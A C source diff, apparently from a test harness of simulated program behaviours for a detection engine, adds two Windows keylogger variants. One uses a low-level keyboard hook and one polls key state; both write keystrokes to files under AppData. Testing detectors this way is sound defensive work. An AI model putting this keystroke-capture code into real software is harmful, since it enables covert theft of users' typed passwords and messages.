@@ -118,6 +118,24 @@ static int act(void) {                       /* обычная программ�
     const wchar_t *f[] = {HOME L"AppData\\Roaming\\Notepad X\\settings.ini", HOME L"Documents\\new note.txt"};
     for (int i = 0; i < 2; i++) { HANDLE h = CreateFileW(f[i], GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); WriteFile(h, "hello", 5, &w, 0); CloseHandle(h); } return 0;
 }
+#elif defined(SIM_typed)
+static HHOOK hk; static HANDLE out; static int seen;
+static LRESULT CALLBACK on_key(int c, WPARAM w, LPARAM l) {
+    if (c >= 0 && w == WM_KEYDOWN) { DWORD n; char b = (char)((KBDLLHOOKSTRUCT *)l)->vkCode; WriteFile(out, &b, 1, &n, 0); if (++seen >= 14) PostQuitMessage(0); }
+    return CallNextHookEx(hk, c, w, l);
+}
+static int act(void) {                       /* пишет нажатия в файл через перехватчик; на поддельном ПК «набирает» сам движок */
+    MSG m; out = CreateFileW(HOME L"AppData\\Roaming\\log.dat", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0);
+    hk = SetWindowsHookExW(WH_KEYBOARD_LL, on_key, GetModuleHandleW(0), 0);
+    while (GetMessageW(&m, 0, 0, 0) > 0) DispatchMessageW(&m);
+    CloseHandle(out); return seen;
+}
+#elif defined(SIM_poll)
+static int act(void) {                       /* то же, но опросом клавиш */
+    DWORD n; int got = 0; HANDLE f = CreateFileW(HOME L"AppData\\Roaming\\keys.dat", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0);
+    for (int i = 0; i < 400 && got < 14; i++) { for (int k = '0'; k <= 'Z'; k++) if (GetAsyncKeyState(k) & 1) { char b = (char)k; WriteFile(f, &b, 1, &n, 0); got++; } Sleep(20); }
+    CloseHandle(f); return got;
+}
 #elif defined(SIM_setup)
 static int act(void) {                       /* обычный установщик: файлы в Program Files, автозапуск, запись об удалении */
     DWORD w; wchar_t me[400]; GetModuleFileNameW(0, me, 400); CreateDirectoryW(L"C:\\Program Files\\My App", 0);
